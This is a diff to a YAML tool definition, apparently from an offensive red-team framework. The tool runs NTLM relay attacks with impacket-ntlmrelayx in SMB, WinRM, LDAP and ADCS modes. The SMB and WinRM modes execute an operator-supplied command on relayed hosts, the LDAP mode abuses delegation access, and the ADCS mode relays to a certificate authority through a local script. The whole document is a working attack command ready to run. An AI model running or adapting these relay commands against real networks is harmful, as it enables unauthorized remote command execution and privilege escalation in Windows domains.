@@ -36,9 +36,9 @@ tool:
   execute_command: >
     bash -c 'printf "{rhost}\n" > /tmp/lazyown_relay_targets.txt;
     case "{mode}" in
-      smb)    impacket-ntlmrelayx --no-http-server --no-wsman-server --no-ldap-server -tf /tmp/lazyown_relay_targets.txt -smb2support -c "{arg1}" ;;
-      winrm)  printf "http://{rhost}@5985/wsman\n" > /tmp/lazyown_relay_targets.txt; impacket-ntlmrelayx --no-smb-server --no-ldap-server --no-wsman-server -tf /tmp/lazyown_relay_targets.txt -c "{arg1}" ;;
-      ldap)   impacket-ntlmrelayx --no-smb-server --no-http-server --no-wsman-server --delegate-access -tf /tmp/lazyown_relay_targets.txt ;;
-      adcs)   certipy-ad relay -target "{rhost}" ;;
+      smb)    impacket-ntlmrelayx --no-http-server --no-wcf-server --no-raw-server --no-rpc-server --no-mssql-server --no-rdp-server --no-winrm-server -tf /tmp/lazyown_relay_targets.txt -smb2support -c "{arg1}" ;;
+      winrm)  printf "http://{rhost}@5985/wsman\n" > /tmp/lazyown_relay_targets.txt; impacket-ntlmrelayx --no-http-server --no-wcf-server --no-raw-server --no-rpc-server --no-mssql-server --no-rdp-server --no-winrm-server -tf /tmp/lazyown_relay_targets.txt -c "{arg1}" ;;
+      ldap)   impacket-ntlmrelayx --no-http-server --no-wcf-server --no-raw-server --no-rpc-server --no-mssql-server --no-rdp-server --no-winrm-server --delegate-access -tf /tmp/lazyown_relay_targets.txt ;;
+      adcs)   python3 modules/relay_capture.py run adcs --rhost {rhost} --relay-ip {lhost} --ca-ip {rhost} ;;
       *) printf "mode must be smb|winrm|ldap|adcs\n"; exit 2 ;;
     esac'
